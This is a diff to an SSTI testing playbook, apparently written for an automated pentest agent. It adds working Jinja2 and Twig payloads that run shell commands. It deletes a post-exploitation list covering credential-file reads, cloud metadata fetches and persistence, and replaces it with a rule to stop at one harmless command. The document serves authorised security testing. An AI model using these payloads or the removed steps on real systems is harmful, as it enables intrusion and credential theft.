@@ -87,6 +87,8 @@ The classic Python class walk — every object exposes its method-resolution-ord
 Locate a useful subclass and call it. Common gadgets when builtins are reachable through globals:
 
 ```jinja
+{{lipsum.__globals__.os.popen('id').read()}}
+{{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}}
 {{cycler.__init__.__globals__.os.popen('id').read()}}
 {{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
@@ -139,7 +141,15 @@ Twig sandbox bypasses are version-specific. The canonical historical gadget (Twi
 {{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter("id")}}
 ```
 
-In Twig 2.x / 3.x, `_self` returns the template name as a string and does not expose `.env`. Bypasses depend on which extensions are loaded and the active sandbox policy; consult Twig's published security advisories and probe with the version-specific gadgets (filter/function abuse, reflection on `_context` in some configs).
+In Twig 2.x / 3.x, `_self` returns the template name as a string and does not expose `.env`. Without the sandbox extension, the array filters accept a PHP callable name, which is the modern one-liner:
+
+```twig
+{{['id']|filter('system')}}
+{{['id']|map('passthru')|join}}
+{{['cat /etc/hostname']|sort('passthru')|join}}
+```
+
+With the sandbox enabled these are blocked; bypasses then depend on the loaded extensions and policy — consult Twig's published security advisories for the installed version.
 
 Smarty `{php}...{/php}` was the historical RCE primitive; deprecated in Smarty 3 and removed in 4. On modern Smarty, the surface is static-method invocation and template-object reflection — `{$smarty.template_object->smarty->...}` walks back to the Smarty engine, and direct static calls on whitelisted classes (e.g. `{Smarty_Internal_Write_File::writeFile(...)}` on misconfigured installs) reach the filesystem. Probe both before assuming Smarty is hardened.
 
@@ -213,13 +223,13 @@ Handlebars itself is harder (default helpers are restricted), but custom helpers
 - Unsafe deserialization gadget invoked through template (Java `ObjectInputStream`, Python `pickle`, PHP `unserialize`)
 - DNS / HTTP exfiltration when shell exec produces no observable output
 
-## Post-Exploitation
+## After RCE — stop at proof
 
-- Environment dump (`env`, `os.environ`, `System.getenv`) — credentials, cloud metadata tokens, internal URLs
-- Cloud metadata fetch (`http://169.254.169.254/latest/meta-data/`, `http://metadata.google.internal/`) — IAM tokens
-- Read filesystem secrets (`.env`, `.aws/credentials`, `~/.ssh/`, `/proc/self/environ`)
-- Lateral via internal HTTP — service mesh endpoints reachable from the rendering host
-- Persistence: cron, scheduled task, systemd unit, `~/.ssh/authorized_keys`, web shell in webroot
+Follow `exploitation/post_exploitation`: one harmless command (`id`, `hostname`),
+then stop. Do not dump the environment, read credential files, query cloud
+metadata or plant anything (cron, keys, web shells). State what those would
+expose — the impact rating does not need them. There is no SSTI scanner in the
+sandbox; the probe tables here are the method.
 
 ## Testing Methodology
 
@@ -231,14 +241,6 @@ Handlebars itself is harder (default helpers are restricted), but custom helpers
 6. **Reach RCE** — pick the shortest gadget chain to a shell-equivalent primitive
 7. **Validate side effects** — DNS callback, file write, sleep — anything observable that proves execution
 
-## Validation
-
-1. Show evaluated output for two distinct expressions (`{{7*7}}` → `49` and `{{7*8}}` → `56`) to rule out coincidence or hard-coded reflection
-2. Demonstrate object access (`{{self.__class__}}`, `${T(java.lang.Class)}`) confirming runtime reflection
-3. Demonstrate side effect — DNS lookup to attacker-controlled domain, sleep with measurable delta, file written to a known path
-4. For RCE: command output captured in response, file written, or OAST callback containing command output
-5. Provide minimal payload — the simplest expression that reaches RCE, not the kitchen-sink polyglot
-
 ## False Positives
 
 - Template syntax reflected literally (`{{7*7}}` rendered as `{{7*7}}`) — that's XSS-shaped, not SSTI
@@ -246,15 +248,6 @@ Handlebars itself is harder (default helpers are restricted), but custom helpers
 - Client-side template engines (Vue, Angular, Mustache running in the browser) — that's client-side template injection, different impact (XSS, not RCE)
 - Markdown / static-site generators that template at build time only, with no user input reaching the build
 - Engines where the output is HTML-escaped before display, masking evaluation as XSS-like reflection — verify with a non-HTML probe (`{{7*7}}` numeric)
-
-## Impact
-
-- Remote code execution on the rendering host (the default outcome — almost every engine leaks a path to it)
-- Server-side data exfiltration via gadget chains (filesystem, env vars, internal HTTP)
-- Cloud credential theft via metadata service access from the compromised host
-- Lateral movement into internal services reachable from the renderer
-- Persistent backdoor via web shell or service-account key planting
-- Build / supply-chain compromise when the templated content is a build artifact
 
 ## Pro Tips
 
@@ -292,14 +285,10 @@ templates, CMS/theme editors, "custom message" fields rendered by staff tools.
 
 ## Proof standard (Baz)
 
-- The evaluation marker (`49`), then one harmless command output (`id`) or file read, captured as `evidence_steps` with `expect`.
-- Name the engine and how it was identified.
+- Two distinct evaluations (`{{7*7}}` = `49`, `{{7*8}}` = `56`) to rule out coincidence, then one harmless command output (`id`) or file read, captured as `evidence_steps` with `expect`. Blind: a DNS hit carrying `$(whoami)` or a sleep delta.
+- Name the engine and how it was identified; give the shortest payload that reached the result, not a polyglot.
 
 ## Triage reality
 
 - Client-side template injection (AngularJS `{{constructor.constructor(...)}}`) is XSS, not SSTI — report it as such.
 - Evaluation without escape (sandboxed, no dangerous objects) is medium at best; RCE is critical.
-
-## Summary
-
-SSTI is fundamentally different from XSS at the same syntactic location: the payload runs on the server, in the host language, with whatever objects the engine exposes. Engine fingerprinting via the math-probe table narrows the search space immediately. From there it's a race between the sandbox's denylist and the language's reflection capability — and the language usually wins. Treat any user input that reaches a template renderer (not a templated context variable) as RCE-shaped until proven sandboxed.
